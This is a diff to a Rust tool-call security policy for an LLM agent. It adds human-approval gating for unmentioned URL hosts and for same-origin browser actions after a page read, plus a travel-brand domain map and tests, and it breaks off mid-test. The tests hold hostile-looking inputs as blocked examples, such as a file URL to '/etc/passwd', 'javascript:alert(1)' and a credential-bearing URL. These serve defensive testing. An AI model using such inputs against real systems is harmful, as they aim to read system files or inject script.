@@ -1330,7 +1330,7 @@ pub const TOOL_REGISTRY: &[ToolRegistryEntry] = &[
         browser_content: true,
         allowed_under_browser_taint: true,
         allowed_under_job_output_taint: false,
-        description: "Read visible text and title from the active browser tab (wrapped as untrusted web content).",
+        description: "Read visible text and title from the active browser tab for pure read-only summarization (wrapped as untrusted web content). Do NOT call browser_read_page before browser_act: reading first triggers content-taint gating — for clicking, typing, filling forms, navigating within a site, or looking up status, call browser_act directly.",
         schema: || json!({
             "type": "object",
             "properties": {
@@ -1386,7 +1386,7 @@ pub const TOOL_REGISTRY: &[ToolRegistryEntry] = &[
         browser_content: true,
         allowed_under_browser_taint: false,
         allowed_under_job_output_taint: false,
-        description: "Perform multi-step interactive web actions (open/navigate start_url, click, draft/fill text, select, smooth scroll) in the browser toward a user goal.",
+        description: "Perform multi-step interactive web actions (open/navigate start_url, click, type, fill forms, look up status, select, smooth scroll) in the browser toward a user goal. Call browser_act DIRECTLY without calling browser_read_page first — browser_act reads the page itself inside its injection-guarded loop, whereas calling browser_read_page first triggers content-taint gating.",
         schema: || json!({
             "type": "object",
             "properties": {
@@ -2778,6 +2778,43 @@ pub fn validate_tool_call(call: &ToolCall) -> Result<String, String> {
 // Per-Turn LLM Security Policy & Parallel Batch Guard
 // ============================================================================
 
+/// Narrow set of fail-closed LLM policy denials eligible for interactive human approval
+/// via a Polkit-style A2UI `ApprovalOverlay` (`Allow` / `Deny`) at the `ActionExecutor`
+/// boundary when a `UrlApprovalRequester` is configured.
+///
+/// SECURITY INVARIANT: Non-`http`/`https` schemes, embedded URL credentials (`user:pass@`),
+/// unknown tools, `ExplicitOnly`/`ReversibleWarn` tools, and ANY exfiltration taint
+/// (`CLIPBOARD`, `JOB_OUTPUT`, `SCREEN`, `WEB_SEARCH`, `LOCAL_CONTENT`, `FILE_METADATA`)
+/// NEVER produce an [`InteractivePolicyChallenge`] — they are unconditionally hard-denied.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum InteractivePolicyChallenge {
+    /// Clean untainted `open_url`, `browser_navigate`, or `browser_act(start_url=...)`
+    /// targeting a valid credential-free `http`/`https` URL on an unmentioned host.
+    UnmentionedUrlHost {
+        tool_name: String,
+        url: String,
+        host: String,
+        registrable_domain: String,
+        goal: Option<String>,
+    },
+    /// Same-origin `browser_act` (without `start_url` or `new_tab`) invoked after
+    /// `browser_read_page` on the exact active browser origin with zero non-browser taint.
+    PostReadSameOriginBrowserAct {
+        origin: String,
+        domain: String,
+        goal: String,
+        tab_id: Option<i64>,
+    },
+}
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct ReadPageContext {
+    tab_id: Option<i64>,
+    origin: String,
+}
+
+const MAX_TURN_APPROVED_URL_HOSTS: usize = 16;
+
 /// Per-turn security policy for LLM-originated tool calls.
 ///
 /// Backed by a single monotone [`AtomicTaintFlags`] join-semilattice (`fetch_or`), so taint
@@ -2794,7 +2831,7 @@ pub fn validate_tool_call(call: &ToolCall) -> Result<String, String> {
 ///   [`classify_tool_call_taint`] ONLY when a tool call actually exposed untrusted data, with
 ///   [`Self::enter_parallel_batch`] deferring same-batch commits until batch completion.
 /// - Validates `open_url` / `browser_navigate` / `browser_act(start_url)` hosts against user
-///   transcripts or `allowed_url_hosts`.
+///   transcripts, `allowed_url_hosts`, or thread-scoped approved hosts.
 /// - Gates `browser_tab_control(force_pinned=true)` on hardened user confirmation plus
 ///   `prior_turn_refused_pinned_tab` tracking.
 /// - Provides a deterministic raw-transcript check gating LLM `delegate_task(mode="execute")`.
@@ -2803,10 +2840,15 @@ pub struct LlmTurnPolicy {
     user_transcript: String,
     user_thread_transcripts: Vec<String>,
     allowed_url_hosts: Vec<String>,
+    approved_url_hosts: std::sync::Mutex<Vec<String>>,
+    interactive_policy_approval_enabled: bool,
     active_browser_origin: Option<String>,
     taint: AtomicTaintFlags,
     single_safe_file_find_path: std::sync::Mutex<Option<String>>,
     pinned_browser_tab_id: std::sync::Mutex<Option<i64>>,
+    pinned_browser_origin: std::sync::Mutex<Option<String>>,
+    read_page_context: std::sync::Mutex<Option<ReadPageContext>>,
+    saw_non_read_browser_content: AtomicBool,
     prior_turn_refused_pinned_tab: AtomicBool,
     saw_pinned_tab_refusal: AtomicBool,
     parallel_batch_depth: AtomicUsize,
@@ -2915,9 +2957,10 @@ impl ParallelBatchPolicy {
         }
     }
 
-    /// Evaluates origin risk class, parallel-batch isolation rules, singleton-per-batch caps,
-    /// and per-turn [`LlmTurnPolicy::check_tool_call`] for `call`.
-    pub fn check_call(&mut self, policy: &LlmTurnPolicy, call: &ToolCall) -> Result<(), String> {
+    /// Evaluates origin risk class, parallel-batch isolation rules, and singleton-per-batch caps
+    /// WITHOUT running [`LlmTurnPolicy::check_tool_call`]. Violations here are unconditionally
+    /// hard-denied and never eligible for interactive approval overlays.
+    pub fn check_batch_guards(&mut self, call: &ToolCall) -> Result<(), String> {
         if let Some(risk) =
             tool_risk(&call.name).filter(|&r| !is_risk_allowed_for_origin(r, ToolOrigin::Llm))
         {
@@ -2999,6 +3042,13 @@ impl ParallelBatchPolicy {
             self.seen_singleton_tools.push(call.name.clone());
         }
 
+        Ok(())
+    }
+
+    /// Evaluates origin risk class, parallel-batch isolation rules, singleton-per-batch caps,
+    /// and per-turn [`LlmTurnPolicy::check_tool_call`] for `call`.
+    pub fn check_call(&mut self, policy: &LlmTurnPolicy, call: &ToolCall) -> Result<(), String> {
+        self.check_batch_guards(call)?;
         policy.check_tool_call(call)
     }
 }
@@ -3009,10 +3059,15 @@ impl LlmTurnPolicy {
             user_transcript: user_transcript.into(),
             user_thread_transcripts: Vec::new(),
             allowed_url_hosts,
+            approved_url_hosts: std::sync::Mutex::new(Vec::new()),
+            interactive_policy_approval_enabled: false,
             active_browser_origin: None,
             taint: AtomicTaintFlags::new(TaintFlags::NONE),
             single_safe_file_find_path: std::sync::Mutex::new(None),
             pinned_browser_tab_id: std::sync::Mutex::new(None),
+            pinned_browser_origin: std::sync::Mutex::new(None),
+            read_page_context: std::sync::Mutex::new(None),
+            saw_non_read_browser_content: AtomicBool::new(false),
             prior_turn_refused_pinned_tab: AtomicBool::new(false),
             saw_pinned_tab_refusal: AtomicBool::new(false),
             parallel_batch_depth: AtomicUsize::new(0),
@@ -3051,8 +3106,8 @@ impl LlmTurnPolicy {
         ParallelBatchPolicy::from_calls(calls)
     }
 
-    /// Pins a follow-up `browser_act` tab ID when a `browser_navigate` or `browser_switch_tab`
-    /// result succeeded and reported a `tab_id`.
+    /// Pins a follow-up `browser_act` tab ID (and its origin) when a `browser_navigate` or
+    /// `browser_switch_tab` result succeeded and reported a `tab_id`.
     pub fn maybe_pin_browser_tab_from_result(&self, result: &ToolResult) {
         if result.ok
             && matches!(
@@ -3060,13 +3115,21 @@ impl LlmTurnPolicy {
                 "browser_navigate" | "browser_switch_tab"
             )
         {
-            if let Some(tid) = result
-                .data
-                .as_ref()
-                .and_then(|d| d.get("tab_id"))
-                .and_then(Value::as_i64)
-            {
-                self.pin_browser_tab(tid);
+            if let Some(d) = result.data.as_ref() {
+                if let Some(tid) = d.get("tab_id").and_then(Value::as_i64) {
+                    self.pin_browser_tab(tid);
+                }
+                if let Some(orig) = d
+                    .get("origin")
+                    .and_then(Value::as_str)
+                    .map(origin_from_url)
+                    .filter(|o| !o.is_empty())
+                {
+                    *self
+                        .pinned_browser_origin
+                        .lock()
+                        .unwrap_or_else(|e| e.into_inner()) = Some(orig);
+                }
             }
         }
     }
@@ -3110,6 +3173,55 @@ impl LlmTurnPolicy {
     pub fn with_user_thread_transcripts(mut self, transcripts: Vec<String>) -> Self {
         self.user_thread_transcripts = transcripts;
         self
+    }
+
+    /// Attaches thread-scoped registrable URL hosts previously approved by the user via Polkit
+    /// `ApprovalOverlay` in earlier turns of the same active thread.
+    pub fn with_approved_url_hosts(self, hosts: Vec<String>) -> Self {
+        for host in hosts {
+            self.record_approved_url_host(&host);
+        }
+        self
+    }
+
+    /// Enables interactive Polkit approval handoff in `BrainOrchestrator` when the caller's
+    /// `ActionExecutor` has a `UrlApprovalRequester` wired (defaults to `false` so headless and
+    /// unit-test callers stay strictly fail-closed before invoking raw tool closures).
+    pub fn with_interactive_policy_approval(mut self, enabled: bool) -> Self {
+        self.interactive_policy_approval_enabled = enabled;
+        self
+    }
+
+    /// Returns `true` when interactive Polkit approval handoff is enabled for this turn.
+    pub fn interactive_policy_approval_enabled(&self) -> bool {
+        self.interactive_policy_approval_enabled
+    }
+
+    /// Records a user-approved registrable hostname onto this turn's policy (normalized,
+    /// deduplicated, and bounded) so follow-up calls in the same turn or thread don't re-nag.
+    pub fn record_approved_url_host(&self, host_or_registrable: &str) {
+        let clean = normalize_allowlist_host(host_or_registrable);
+        if clean.is_empty() || clean.chars().any(|c| c.is_control() || c.is_whitespace()) {
+            return;
+        }
+        let mut guard = self
+            .approved_url_hosts
+            .lock()
+            .unwrap_or_else(|e| e.into_inner());
+        if !guard.contains(&clean) {
+            if guard.len() >= MAX_TURN_APPROVED_URL_HOSTS {
+                guard.remove(0);
+            }
+            guard.push(clean);
+        }
+    }
+
+    /// Returns a cloned snapshot of registrable URL hosts approved for this turn/thread.
+    pub fn approved_url_hosts(&self) -> Vec<String> {
+        self.approved_url_hosts
+            .lock()
+            .unwrap_or_else(|e| e.into_inner())
+            .clone()
     }
 
     /// Attaches the currently active browser tab's normalized `http`/`https` origin so
@@ -3264,6 +3376,55 @@ impl LlmTurnPolicy {
             self.join_taint(produced)
         };
 
+        if produced.contains(TaintFlags::BROWSER_CONTENT) {
+            if result.name == "browser_read_page" && result.ok {
+                let read_origin = result
+                    .data
+                    .as_ref()
+                    .and_then(|d| d.get("origin"))
+                    .and_then(Value::as_str)
+                    .map(origin_from_url)
+                    .filter(|o| !o.is_empty());
+                let read_tab_id = result
+                    .data
+                    .as_ref()
+                    .and_then(|d| d.get("tab_id"))
+                    .and_then(Value::as_i64);
+                let mut guard = self
+                    .read_page_context
+                    .lock()
+                    .unwrap_or_else(|e| e.into_inner());
+                match (read_origin, guard.as_ref()) {
+                    (Some(origin), None) => {
+                        *guard = Some(ReadPageContext {
+                            tab_id: read_tab_id,
+                            origin,
+                        });
+                    }
+                    (Some(origin), Some(prev)) if prev.origin == origin => {
+                        if let Some(tid) = read_tab_id {
+                            *guard = Some(ReadPageContext {
+                                tab_id: Some(tid),
+                                origin,
+                            });
+                        }
+                    }
+                    _ => {
+                        *guard = None;
+                        self.saw_non_read_browser_content
+                            .store(true, Ordering::SeqCst);
+                    }
+                }
+            } else {
+                self.saw_non_read_browser_content
+                    .store(true, Ordering::SeqCst);
+                *self
+                    .read_page_context
+                    .lock()
+                    .unwrap_or_else(|e| e.into_inner()) = None;
+            }
+        }
+
         if result.name == "file_find" {
             if produced == TaintFlags::FILE_METADATA {
                 let already_file_tainted = prev_taint.contains(TaintFlags::FILE_METADATA);
@@ -3351,6 +3512,197 @@ impl LlmTurnPolicy {
             .pinned_browser_tab_id
             .lock()
             .unwrap_or_else(|e| e.into_inner())
+    }
+
+    /// Returns the normalized `http`/`https` origin pinned by a prior `browser_navigate` or
+    /// `browser_switch_tab` in this turn, if any.
+    pub fn pinned_browser_origin(&self) -> Option<String> {
+        self.pinned_browser_origin
+            .lock()
+            .unwrap_or_else(|e| e.into_inner())
+            .clone()
+    }
+
+    /// Classifies whether a denied LLM tool call falls into one of the two narrowly-scoped
+    /// interactive human-approval gates:
+    /// 1. Clean untainted `open_url` / `browser_navigate` / `browser_act(start_url=...)`
+    ///    failing ONLY the unmentioned-host check (strictly `http`/`https`, zero credentials).
+    /// 2. Same-origin `browser_act` (without `start_url` or `new_tab`) invoked after
+    ///    `browser_read_page` on the exact active/pinned browser origin with ZERO non-browser
+    ///    taint (`CLIPBOARD`, `JOB_OUTPUT`, `SCREEN`, `WEB_SEARCH`, `LOCAL_CONTENT`,
+    ///    `FILE_METADATA`).
+    ///
+    /// Returns `None` for every hard-blocked condition so non-`http`/`https` schemes, embedded
+    /// credentials, unknown/disallowed tools, cross-origin `start_url`, and exfiltration taint
+    /// NEVER trigger an approval overlay.
+    pub fn classify_interactive_challenge(
+        &self,
+        call: &ToolCall,
+    ) -> Option<InteractivePolicyChallenge> {
+        let known_risk = tool_risk(&call.name)?;
+        if !is_risk_allowed_for_origin(known_risk, ToolOrigin::Llm) {
+            return None;
+        }
+
+        let taint = self.taint_flags();
+
+        // Case 1: Clean untainted turn hitting ONLY the unmentioned-host check.
+        if taint.is_empty() {
+            let (raw_url, goal) = match call.name.as_str() {
+                "open_url" | "browser_navigate" => {
+                    let raw = call
+                        .args
+                        .get("url")
+                        .and_then(Value::as_str)
+                        .map(str::trim)
+                        .filter(|s| !s.is_empty())?;
+                    (raw, None)
+                }
+                "browser_act" => {
+                    if let Some(pinned) = self.pinned_browser_tab() {
+                        if let Some(req_tid) = call.args.get("tab_id").and_then(Value::as_i64) {
+                            if req_tid != pinned {
+                                return None;
+                            }
+                        }
+                    }
+                    let raw_start = call
+                        .args
+                        .get("start_url")
+                        .and_then(Value::as_str)
+                        .map(str::trim)
+                        .filter(|s| !s.is_empty())?;
+                    let goal = call
+                        .args
+                        .get("goal")
+                        .and_then(Value::as_str)
+                        .and_then(|g| validate_job_text(g).ok())?;
+                    (raw_start, Some(goal))
+                }
+                _ => return None,
+            };
+
+            let safe_url = is_allowed_http_url(raw_url).ok()?;
+            let parsed = Url::parse(&safe_url).ok()?;
+            if !parsed.username().is_empty() || parsed.password().is_some() {
+                return None;
+            }
+            let host = parsed
+                .host_str()?
+                .trim()
+                .trim_end_matches('.')
+                .to_ascii_lowercase();
+            if host.is_empty() {
+                return None;
+            }
+            if self.check_tool_call(call).is_ok() {
+                return None;
+            }
+
+            let (registrable_domain, _) = extract_registrable_domain(&host);
+            return Some(InteractivePolicyChallenge::UnmentionedUrlHost {
+                tool_name: call.name.clone(),
+                url: safe_url,
+                host,
+                registrable_domain,
+                goal,
+            });
+        }
+
+        // Case 2: Same-origin `browser_act` (without `start_url` or `new_tab`) after
+        // `browser_read_page` with ZERO non-browser taint.
+        if call.name != "browser_act" {
+            return None;
+        }
+        let non_browser_bits = taint.bits() & !TaintFlags::BROWSER_ANY.bits();
+        if !taint.contains(TaintFlags::BROWSER_CONTENT) || non_browser_bits != 0 {
+            return None;
+        }
+        if self.saw_non_read_browser_content.load(Ordering::SeqCst) {
+            return None;
+        }
+        if call
+            .args
+            .get("new_tab")
+            .and_then(Value::as_bool)
+            .unwrap_or(false)
+        {
+            return None;
+        }
+        if call
+            .args
+            .get("start_url")
+            .and_then(Value::as_str)
+            .map(str::trim)
+            .is_some_and(|s| !s.is_empty())
+        {
+            return None;
+        }
+        let goal = call
+            .args
+            .get("goal")
+            .and_then(Value::as_str)
+            .and_then(|g| validate_job_text(g).ok())?;
+
+        let read_ctx = self
+            .read_page_context
+            .lock()
+            .unwrap_or_else(|e| e.into_inner())
+            .clone()?;
+        if read_ctx.origin.is_empty() {
+            return None;
+        }
+
+        let expected_origin = self
+            .pinned_browser_origin()
+            .or_else(|| self.active_browser_origin.clone());
+        if let Some(expected) = expected_origin.as_deref() {
+            if expected.is_empty() || expected != read_ctx.origin {
+                return None;
+            }
+        }
+
+        let requested_tab = call.args.get("tab_id").and_then(Value::as_i64);
+        let pinned_tab = self.pinned_browser_tab();
+        if let (Some(pinned), Some(read_tid)) = (pinned_tab, read_ctx.tab_id) {
+            if pinned != read_tid {
+                return None;
+            }
+        }
+        if let Some(pinned) = pinned_tab {
+            if let Some(req) = requested_tab {
+                if req != pinned {
+                    return None;
+                }
+            }
+        }
+        if let Some(read_tid) = read_ctx.tab_id {
+            if let Some(req) = requested_tab {
+                if req != read_tid {
+                    return None;
+                }
+            }
+        }
+
+        let parsed_origin = Url::parse(&read_ctx.origin).ok()?;
+        if !matches!(parsed_origin.scheme(), "http" | "https") {
+            return None;
+        }
+        let domain = parsed_origin
+            .host_str()?
+            .trim()
+            .trim_end_matches('.')
+            .to_ascii_lowercase();
+        if domain.is_empty() {
+            return None;
+        }
+        let effective_tab_id = pinned_tab.or(read_ctx.tab_id);
+        Some(InteractivePolicyChallenge::PostReadSameOriginBrowserAct {
+            origin: read_ctx.origin,
+            domain,
+            goal,
+            tab_id: effective_tab_id,
+        })
     }
 
     /// Returns `true` only when BOTH the raw user transcript contains explicit edit/fix/build/change
@@ -3613,11 +3965,13 @@ impl LlmTurnPolicy {
         if matches!(call.name.as_str(), "open_url" | "browser_navigate") {
             let raw_url = required_str(&call.args, "url")?;
             is_allowed_http_url(raw_url)?;
-            validate_llm_open_url_host_with_thread(
+            let approved = self.approved_url_hosts();
+            validate_llm_open_url_host_with_thread_and_approved(
                 raw_url,
                 &self.user_transcript,
                 &self.user_thread_transcripts,
                 &self.allowed_url_hosts,
+                &approved,
             )?;
         }
 
@@ -3661,11 +4015,13 @@ impl LlmTurnPolicy {
                         !active.is_empty() && origin_from_url(&safe_url) == active
                     });
                 if !matches_active_origin {
-                    validate_llm_open_url_host_with_thread(
+                    let approved = self.approved_url_hosts();
+                    validate_llm_open_url_host_with_thread_and_approved(
                         raw_start_url,
                         &self.user_transcript,
                         &self.user_thread_transcripts,
                         &self.allowed_url_hosts,
+                        &approved,
                     )?;
                 }
             }
@@ -4849,6 +5205,22 @@ pub fn validate_llm_open_url_host_with_thread(
     user_thread_transcripts: &[String],
     allowed_hosts: &[String],
 ) -> Result<String, String> {
+    validate_llm_open_url_host_with_thread_and_approved(
+        raw_url,
+        user_transcript,
+        user_thread_transcripts,
+        allowed_hosts,
+        &[],
+    )
+}
+
+fn validate_llm_open_url_host_with_thread_and_approved(
+    raw_url: &str,
+    user_transcript: &str,
+    user_thread_transcripts: &[String],
+    allowed_hosts: &[String],
+    approved_hosts: &[String],
+) -> Result<String, String> {
     let validated = validate_url(raw_url)?;
     let parsed = Url::parse(&validated).map_err(|e| format!("invalid URL '{validated}': {e}"))?;
 
@@ -4870,7 +5242,9 @@ pub fn validate_llm_open_url_host_with_thread(
         return Err("URL is missing a host".to_string());
     }
 
-    if host_matches_allowlist(&host, allowed_hosts) {
+    if host_matches_allowlist(&host, allowed_hosts)
+        || host_matches_approved_hosts(&host, approved_hosts)
+    {
         return Ok(validated);
     }
 
@@ -4916,6 +5290,8 @@ fn transcript_mentions_brand_for_host(transcript: &str, host: &str) -> bool {
             &["google docs", "google drive"],
             &["docs.google.com", "drive.google.com"],
         ),
+        (&["google flights"], &["flights.google.com", "google.com"]),
+        (&["google maps"], &["maps.google.com", "google.com"]),
         (&["google"], &["google.com"]),
         (&["reddit"], &["reddit.com"]),
         (&["wikipedia", "wiki"], &["wikipedia.org"]),
@@ -4926,6 +5302,23 @@ fn transcript_mentions_brand_for_host(transcript: &str, host: &str) -> bool {
         (&["claude"], &["claude.ai"]),
         (&["hacker news", "hackernews"], &["news.ycombinator.com"]),
         (&["stack overflow", "stackoverflow"], &["stackoverflow.com"]),
+        (&["indigo", "goindigo"], &["goindigo.in"]),
+        (&["air india", "airindia"], &["airindia.com", "airindia.in"]),
+        (
+            &["skyscanner"],
+            &["skyscanner.com", "skyscanner.co.in", "skyscanner.net"],
+        ),
+        (&["makemytrip", "make my trip"], &["makemytrip.com"]),
+        (&["booking.com"], &["booking.com"]),
+        (
+            &["expedia"],
+            &["expedia.com", "expedia.co.in", "expedia.co.uk"],
+        ),
+        (&["kayak"], &["kayak.com", "kayak.co.in", "kayak.co.uk"]),
+        (&["airbnb"], &["airbnb.com", "airbnb.co.in"]),
+        (&["uber"], &["uber.com", "m.uber.com"]),
+        (&["swiggy"], &["swiggy.com"]),
+        (&["zomato"], &["zomato.com"]),
     ];
 
     let lower = transcript.to_lowercase();
@@ -4951,10 +5344,10 @@ fn transcript_mentions_brand_for_host(transcript: &str, host: &str) -> bool {
                 }
             } else if alias.contains(' ') {
                 let phrase_parts: Vec<&str> = alias.split_whitespace().collect();
-                if phrase_parts.len() == 2
+                if !phrase_parts.is_empty()
                     && tokens
-                        .windows(2)
-                        .any(|w| w[0] == phrase_parts[0] && w[1] == phrase_parts[1])
+                        .windows(phrase_parts.len())
+                        .any(|w| w == phrase_parts.as_slice())
                 {
                     return true;
                 }
@@ -4966,6 +5359,45 @@ fn transcript_mentions_brand_for_host(transcript: &str, host: &str) -> bool {
 
     false
 }
+
+const MULTI_PART_SUFFIXES: &[&str] = &[
+    "co.uk",
+    "org.uk",
+    "ac.uk",
+    "gov.uk",
+    "com.au",
+    "net.au",
+    "org.au",
+    "co.jp",
+    "ne.jp",
+    "or.jp",
+    "co.nz",
+    "com.br",
+    "com.cn",
+    "co.in",
+    "com.mx",
+    "co.za",
+    "co.kr",
+    "com.sg",
+    "com.tw",
+    "com.hk",
+    "co.il",
+    "com.tr",
+    "com.ar",
+    "com.pl",
+    "github.io",
+    "gitlab.io",
+    "pages.dev",
+    "workers.dev",
+    "vercel.app",
+    "netlify.app",
+    "herokuapp.com",
+    "appspot.com",
+    "web.app",
+    "firebaseapp.com",
+    "amazonaws.com",
+    "googleapis.com",
+];
 
 /// Extracts `(registrable_domain, optional_primary_sld_label)` for a lowercased hostname.
 pub fn extract_registrable_domain(host: &str) -> (String, Option<String>) {
@@ -4983,45 +5415,6 @@ pub fn extract_registrable_domain(host: &str) -> (String, Option<String>) {
         return (clean, None);
     }
 
-    const MULTI_PART_SUFFIXES: &[&str] = &[
-        "co.uk",
-        "org.uk",
-        "ac.uk",
-        "gov.uk",
-        "com.au",
-        "net.au",
-        "org.au",
-        "co.jp",
-        "ne.jp",
-        "or.jp",
-        "co.nz",
-        "com.br",
-        "com.cn",
-        "co.in",
-        "com.mx",
-        "co.za",
-        "co.kr",
-        "com.sg",
-        "com.tw",
-        "com.hk",
-        "co.il",
-        "com.tr",
-        "com.ar",
-        "com.pl",
-        "github.io",
-        "gitlab.io",
-        "pages.dev",
-        "workers.dev",
-        "vercel.app",
-        "netlify.app",
-        "herokuapp.com",
-        "appspot.com",
-        "web.app",
-        "firebaseapp.com",
-        "amazonaws.com",
-        "googleapis.com",
-    ];
-
     let n = labels.len();
     let tail2 = format!("{}.{}", labels[n - 2], labels[n - 1]);
     if n >= 3 && MULTI_PART_SUFFIXES.contains(&tail2.as_str()) {
@@ -5034,18 +5427,47 @@ pub fn extract_registrable_domain(host: &str) -> (String, Option<String>) {
     }
 }
 
+fn normalize_allowlist_host(raw: &str) -> String {
+    raw.trim()
+        .trim_start_matches("*.")
+        .trim_start_matches('.')
+        .trim_end_matches('.')
+        .to_ascii_lowercase()
+}
+
 fn host_matches_allowlist(host: &str, allowed_hosts: &[String]) -> bool {
     for raw in allowed_hosts {
-        let entry = raw
-            .trim()
-            .trim_start_matches("*.")
-            .trim_start_matches('.')
-            .trim_end_matches('.')
-            .to_ascii_lowercase();
+        let entry = normalize_allowlist_host(raw);
         if entry.is_empty() {
             continue;
         }
         if host == entry || host.ends_with(&format!(".{entry}")) {
+            return true;
+        }
+    }
+    false
+}
+
+fn host_matches_approved_hosts(host: &str, approved_hosts: &[String]) -> bool {
+    for raw in approved_hosts {
+        let entry = normalize_allowlist_host(raw);
+        if entry.is_empty() {
+            continue;
+        }
+        if host == entry {
+            return true;
+        }
+        // Only allow subdomain matching for multi-label non-IP registrable domains
+        // (never single-label hosts like "com"/"localhost", IP literals like "127.0.0.1"
+        // or "[::1]", or shared multi-part public/hosting suffixes like "github.io").
+        let unbracketed = entry
+            .strip_prefix('[')
+            .and_then(|s| s.strip_suffix(']'))
+            .unwrap_or(&entry);
+        let allow_subdomain_wildcard = entry.contains('.')
+            && unbracketed.parse::<IpAddr>().is_err()
+            && !MULTI_PART_SUFFIXES.contains(&entry.as_str());
+        if allow_subdomain_wildcard && host.ends_with(&format!(".{entry}")) {
             return true;
         }
     }
@@ -5156,10 +5578,11 @@ fn is_generic_url_stopword(word: &str) -> bool {
             | "orca"
             | "hey"
             | "summarize"
+            | "booking"
     )
 }
 
-pub(crate) fn origin_from_url(url: &str) -> String {
+pub fn origin_from_url(url: &str) -> String {
     Url::parse(url)
         .ok()
         .filter(|u| matches!(u.scheme(), "http" | "https"))
@@ -7128,5 +7551,290 @@ mod tests {
                 "at most one file_open may pass in any parallel batch"
             );
         }
+    }
+
+    #[test]
+    fn brand_domain_map_resolves_travel_and_everyday_brands_without_false_booking_match() {
+        for (transcript, url) in [
+            (
+                "check google flights to Bengaluru",
+                "https://www.google.com/travel/flights",
+            ),
+            (
+                "open google maps for traffic",
+                "https://www.google.com/maps",
+            ),
+            (
+                "check my IndiGo flight AB12CD",
+                "https://www.goindigo.in/manage-booking",
+            ),
+            (
+                "open Air India manage booking",
+                "https://www.airindia.com/in/en/manage.html",
+            ),
+            (
+                "search flights on Skyscanner",
+                "https://www.skyscanner.com/",
+            ),
+            ("check MakeMyTrip fares", "https://www.makemytrip.com/"),
+            (
+                "look on make my trip for hotels",
+                "https://www.makemytrip.com/hotels",
+            ),
+            ("open booking.com hotels", "https://www.booking.com/"),
+            ("search Expedia flights", "https://www.expedia.com/"),
+            ("compare flights on Kayak", "https://www.kayak.com/"),
+            ("find stays on Airbnb", "https://www.airbnb.com/"),
+            ("open Uber ride status", "https://www.uber.com/"),
+            ("order dinner on Swiggy", "https://www.swiggy.com/"),
+            ("check Zomato delivery", "https://www.zomato.com/"),
+        ] {
+            let p = LlmTurnPolicy::new(transcript, vec![]);
+            let call = ToolCall {
+                name: "open_url".to_string(),
+                args: json!({ "url": url }),
+            };
+            assert!(
+                p.check_tool_call(&call).is_ok(),
+                "transcript {transcript:?} must allow {url}"
+            );
+        }
+
+        // Bare word "booking" (e.g. "check my flight booking AB12CD") MUST NOT auto-allow booking.com!
+        let p_generic_booking = LlmTurnPolicy::new("check my flight booking AB12CD", vec![]);
+        let booking_call = ToolCall {
+            name: "open_url".to_string(),
+            args: json!({ "url": "https://www.booking.com/" }),
+        };
+        assert!(
+            p_generic_booking.check_tool_call(&booking_call).is_err(),
+            "generic word 'booking' must not implicitly allow booking.com"
+        );
+    }
+
+    #[test]
+    fn interactive_challenge_classification_preserves_monotone_check_and_blocks_hard_denials() {
+        let p = LlmTurnPolicy::new("check flight AB12CD", vec![]);
+        let open_unmentioned = ToolCall {
+            name: "open_url".to_string(),
+            args: json!({ "url": "https://manage.example-airline.example/status/AB12CD" }),
+        };
+        // `check_tool_call` stays strictly fail-closed until explicitly approved.
+        assert!(p.check_tool_call(&open_unmentioned).is_err());
+        assert_eq!(
+            p.classify_interactive_challenge(&open_unmentioned),
+            Some(InteractivePolicyChallenge::UnmentionedUrlHost {
+                tool_name: "open_url".to_string(),
+                url: "https://manage.example-airline.example/status/AB12CD".to_string(),
+                host: "manage.example-airline.example".to_string(),
+                registrable_domain: "example-airline.example".to_string(),
+                goal: None,
+            })
+        );
+
+        // Recording approved registrable host satisfies `check_tool_call` and clears challenge.
+        p.record_approved_url_host("example-airline.example");
+        assert!(p.check_tool_call(&open_unmentioned).is_ok());
+        assert!(p
+            .classify_interactive_challenge(&open_unmentioned)
+            .is_none());
+
+        // Hard blocks NEVER produce an interactive challenge.
+        let p_clean = LlmTurnPolicy::new("check flight AB12CD", vec![]);
+        for hard_blocked in [
+            ToolCall {
+                name: "open_url".to_string(),
+                args: json!({ "url": "https://user:secret@example-airline.example/" }),
+            },
+            ToolCall {
+                name: "browser_navigate".to_string(),
+                args: json!({ "url": "file:///etc/passwd" }),
+            },
+            ToolCall {
+                name: "browser_navigate".to_string(),
+                args: json!({ "url": "javascript:alert(1)" }),
+            },
+            ToolCall {
+                name: "browser_act".to_string(),
+                args: json!({
+                    "goal": "open settings",
+                    "start_url": "chrome://settings"
+                }),
+            },
+            ToolCall {
+                name: "system_lock".to_string(),
+                args: json!({}),
+            },
+            ToolCall {
+                name: "unknown_custom_tool".to_string(),
+                args: json!({}),
+            },
+        ] {
+            assert!(
+                p_clean
+                    .classify_interactive_challenge(&hard_blocked)
+                    .is_none(),
+                "hard-blocked call {:?} must never produce interactive challenge",
+                hard_blocked.name
+            );
+        }
+
+        // Exfiltration taint NEVER produces an interactive challenge.
+        for flag in [
+            TaintFlags::CLIPBOARD,
+            TaintFlags::JOB_OUTPUT,
+            TaintFlags::SCREEN,
+            TaintFlags::WEB_SEARCH,
+            TaintFlags::LOCAL_CONTENT,
+            TaintFlags::FILE_METADATA,
+        ] {
+            let tainted = LlmTurnPolicy::new("check flight AB12CD", vec![]);
+            tainted.join_taint(flag);
+            assert!(
+                tainted
+                    .classify_interactive_challenge(&open_unmentioned)
+                    .is_none(),
+                "taint {flag} must block interactive URL challenge"
+            );
+        }
+
+        // Same-origin post-read `browser_act` classifies cleanly while `check_tool_call` stays Err.
+        let p_read = LlmTurnPolicy::new("check booking AB12CD on this tab", vec![])
+            .with_active_browser_origin(Some("https://example-airline.example".to_string()));
+        let read_call = ToolCall {
+            name: "browser_read_page".to_string(),
+            args: json!({}),
+        };
+        let read_res = ToolResult {
+            name: "browser_read_page".to_string(),
+            args: json!({}),
+            risk: RiskClass::ReadOnly,
+            ok: true,
+            exec_ms: 10,
+            summary: "Read page.".to_string(),
+            data: Some(json!({
+                "tab_id": 42,
+                "origin": "https://example-airline.example",
+                "content": "<untrusted_web_content>Manage Booking</untrusted_web_content>"
+            })),
+        };
+        p_read.observe_tool_result(&read_call, &read_res);
+
+        let same_origin_act = ToolCall {
+            name: "browser_act".to_string(),
+            args: json!({ "goal": "Enter booking AB12CD and check status" }),
+        };
+        assert!(
+            p_read.check_tool_call(&same_origin_act).is_err(),
+            "check_tool_call itself must remain strictly fail-closed under BROWSER_CONTENT"
+        );
+        assert_eq!(
+            p_read.classify_interactive_challenge(&same_origin_act),
+            Some(InteractivePolicyChallenge::PostReadSameOriginBrowserAct {
+                origin: "https://example-airline.example".to_string(),
